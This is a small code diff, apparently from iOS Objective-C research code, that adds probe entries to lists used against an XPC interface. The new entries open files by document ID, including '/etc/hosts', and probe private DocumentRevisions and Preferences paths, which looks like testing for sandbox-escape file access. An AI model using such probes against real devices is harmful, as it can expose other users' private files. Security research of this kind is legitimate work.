@@ -2314,6 +2314,7 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                 struct { const char *label; uint64_t altDoc; const char *path; } openCases[] = {
                                     { "fh+docid_minus1", (xpcDocId > 1 ? xpcDocId - 1 : 1), NULL },
                                     { "fh+docid_1", 1ULL, NULL },
+                                    { "fh+docid_3", 3ULL, NULL },
                                     { "fh+docid_5", 5ULL, NULL },
                                     { "fh+docid_10", 10ULL, NULL },
                                     { "etc_hosts+ownDoc", xpcDocId, "/etc/hosts" },
@@ -2374,6 +2375,8 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                 NSArray<NSString *> *probePaths = @[
                                     cacheDir,
                                     @"/private/var/mobile/.DocumentRevisions-V100/PerUID/501",
+                                    @"/private/var/mobile/.DocumentRevisions-V100/PerUID/501/3",
+                                    @"/private/var/mobile/.DocumentRevisions-V100/staging",
                                     @"/var/mobile/Library/Preferences"
                                 ];
                                 for (NSString *lp in probePaths) {
